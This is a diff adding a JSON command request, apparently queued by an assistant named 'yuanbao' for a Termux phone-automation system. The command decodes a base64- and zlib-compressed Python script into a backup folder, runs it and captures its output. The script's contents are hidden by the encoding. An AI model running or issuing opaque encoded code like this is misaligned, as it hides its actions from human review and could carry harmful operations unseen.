@@ -1,0 +1,12 @@
+{
+  "schema_version": "2",
+  "command": "echo SES_K17; B=/data/data/com.termux/files/home/Sesame-AG/backup; timeout 25 python3 -c \"import zlib,base64;open('$B/k17_db.py','wb').write(zlib.decompress(base64.b64decode('eNptkltr20AQhd/1K6YqJlKrynZSSiswpW78EAitsf1QaoyR16N4y2pX3Rkldn99d3UJDs6C0GV2vnPOjt6+GdZkhzuph6gfoTrxweibQJaVsQz0V0nGmwQMJfCHjE6ADjVLFcxhAuGQ9iK3+6Gialuafa2Q0v0uDCorNUfh7XQ7+3W3XC1DD0irnA8pHiUxRfM4gXB593t2VnpAJvkPXQ1kcdkAqAjhwzgOXFUbvtyRgc2l27M8EWM5O0oO2J6yANwSzm+XJhVGaxTOYCEVZiG8h7m7wq8uAk6scZZqKycrW2MCLEs0NU8+xQ2G8x050tquRxsojAULUoNwHlDUjFFIqBwadF4iFNaUnei2zJ0nC08HtAh8qnBy5VgKr8J405C7M1t9m97P/IF5pVbTy7CX8Z/aNI2VPlq/hFGdt/Hr3iqbP5Q5NLpbqQsTDSgOYQDceeiXNU+edBnrXZtpQKBkKRmuR217WiCLQ65UFL8A9aF8Hjfw7z/vfTRv1L39cI8KdeTV4pd9z+59bZ2NrzdZzwJYhO2/mO7rsqJoTWyjY7zOvnQjOTaNmwRQU21xm5OQ7TjPVPAosGKYNTdpNOQE+Cyymi0WrWcPRwf/PNq0zSIVyhC6oK8jzod5O205PWT80VP+A3kBCvY=')))\" && echo PUT_OK; timeout 45 python3 $B/k17_db.py 2>&1 | head -c 3000; echo END",
+  "cmd": "echo SES_K17; B=/data/data/com.termux/files/home/Sesame-AG/backup; timeout 25 python3 -c \"import zlib,base64;open('$B/k17_db.py','wb').write(zlib.decompress(base64.b64decode('eNptkltr20AQhd/1K6YqJlKrynZSSiswpW78EAitsf1QaoyR16N4y2pX3Rkldn99d3UJDs6C0GV2vnPOjt6+GdZkhzuph6gfoTrxweibQJaVsQz0V0nGmwQMJfCHjE6ADjVLFcxhAuGQ9iK3+6Gialuafa2Q0v0uDCorNUfh7XQ7+3W3XC1DD0irnA8pHiUxRfM4gXB593t2VnpAJvkPXQ1kcdkAqAjhwzgOXFUbvtyRgc2l27M8EWM5O0oO2J6yANwSzm+XJhVGaxTOYCEVZiG8h7m7wq8uAk6scZZqKycrW2MCLEs0NU8+xQ2G8x050tquRxsojAULUoNwHlDUjFFIqBwadF4iFNaUnei2zJ0nC08HtAh8qnBy5VgKr8J405C7M1t9m97P/IF5pVbTy7CX8Z/aNI2VPlq/hFGdt/Hr3iqbP5Q5NLpbqQsTDSgOYQDceeiXNU+edBnrXZtpQKBkKRmuR217WiCLQ65UFL8A9aF8Hjfw7z/vfTRv1L39cI8KdeTV4pd9z+59bZ2NrzdZzwJYhO2/mO7rsqJoTWyjY7zOvnQjOTaNmwRQU21xm5OQ7TjPVPAosGKYNTdpNOQE+Cyymi0WrWcPRwf/PNq0zSIVyhC6oK8jzod5O205PWT80VP+A3kBCvY=')))\" && echo PUT_OK; timeout 45 python3 $B/k17_db.py 2>&1 | head -c 3000; echo END",
+  "cwd": "/data/data/com.termux/files/home/phone-automation-system",
+  "env": {},
+  "timeout": 100,
+  "output_format": "text",
+  "requested_by": "yuanbao",
+  "requested_at": "2026-12-26T04:43:52Z",
+  "request_id": "4536fdb5-a180-4d6e-8450-57bc318b609e"
+}
